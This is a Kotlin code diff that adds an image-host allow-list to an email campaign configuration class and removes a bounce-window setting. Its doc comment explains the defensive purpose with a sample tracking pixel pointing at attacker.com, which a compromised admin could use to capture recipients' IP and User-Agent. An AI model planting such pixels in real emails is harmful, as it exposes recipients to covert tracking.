@@ -56,11 +56,22 @@ data class EmailCampaignsProperties(
     @field:Min(1)
     val pauseThresholdMinSends: Int = 100,
 
-    /** Rolling window over which bounce/complaint rates are evaluated. */
-    @field:Min(1)
-    val pauseThresholdWindowMinutes: Int = 5,
-
     /** Per-recipient retry ceiling before marking FAILED. */
     @field:Min(1)
     val maxAttempts: Int = 3,
+
+    /**
+     * Allow-list of hosts for `<img src>` URLs in operator-authored campaign
+     * bodies. CSV. Empty list (the default for `app.email.campaigns.allowed-image-hosts`)
+     * means "accept anything jsoup permits" — only safe when there's a
+     * separate content-review step before /schedule. Set in production to
+     * prevent insider-threat tracking-pixel exfiltration (a compromised
+     * ADMIN can embed `<img src="https://attacker.com/track">` and reveal
+     * the IP + User-Agent of every recipient who opens the email).
+     *
+     * Comparison is case-insensitive on host name only (port + path
+     * ignored). Subdomains DO NOT match — `cdn.qleex.com` does not match
+     * `qleex.com`; list both explicitly if needed.
+     */
+    val allowedImageHosts: List<String> = emptyList(),
 )
